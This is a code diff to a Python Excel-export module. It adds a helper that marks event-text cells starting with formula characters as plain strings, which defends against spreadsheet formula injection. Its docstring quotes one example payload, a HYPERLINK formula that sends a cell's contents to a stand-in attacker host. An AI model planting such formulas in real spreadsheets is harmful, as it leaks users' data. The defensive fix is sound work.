@@ -261,14 +261,31 @@ def write_event_bodies_excel(bodies, path):
     wb = Workbook()
     ws = wb.active
     ws.title = "New Events"
-    ws.append(columns)
+    _append_text_safe(ws, columns)
     for row in rows:
-        ws.append([_cell(row.get(column)) for column in columns])
+        _append_text_safe(ws, [_cell(row.get(column)) for column in columns])
     ws.freeze_panes = "B2"
     for index, column in enumerate(columns, start=1):
         longest = max([len(column)] + [len(str(_cell(row.get(column)) or "")) for row in rows])
         ws.column_dimensions[ws.cell(row=1, column=index).column_letter].width = min(longest + 2, 50)
     wb.save(path)
+
+
+FORMULA_STARTS = ("=", "+", "-", "@", "\t", "\r")  # what spreadsheets may treat as a formula
+
+
+def _append_text_safe(ws, values):
+    """Append a row, keeping every piece of text as text.
+
+    openpyxl stores a string starting with "=" as a live formula, so event text such as
+    =HYPERLINK("https://evil.example/?"&A1) would run when the file is opened. Mark such
+    cells as plain strings instead; the value itself is kept exactly.
+    """
+    ws.append(values)
+    for cell in ws[ws.max_row]:
+        if isinstance(cell.value, str) and cell.value.startswith(FORMULA_STARTS):
+            cell.data_type = "s"
+            cell.quotePrefix = True  # Excel shows it as text, and keeps it text when edited
 
 
 def _cell(value):
@@ -392,11 +409,12 @@ def write_excel(
     wb = Workbook()
     ws = wb.active
     ws.title = "Model Events"
-    ws.append(["Name", "End Date", "Url", "Recurring Dates"])
+    _append_text_safe(ws, ["Name", "End Date", "Url", "Recurring Dates"])
     recurring = recurring or recurring_dates(start, week, occurrences, weekday)
     recurring_by_id = recurring_by_id or {}
     for e in events:
-        ws.append(
+        _append_text_safe(
+            ws,
             [
                 display_name(e.get("Name")),
                 e.get("EndDate"),
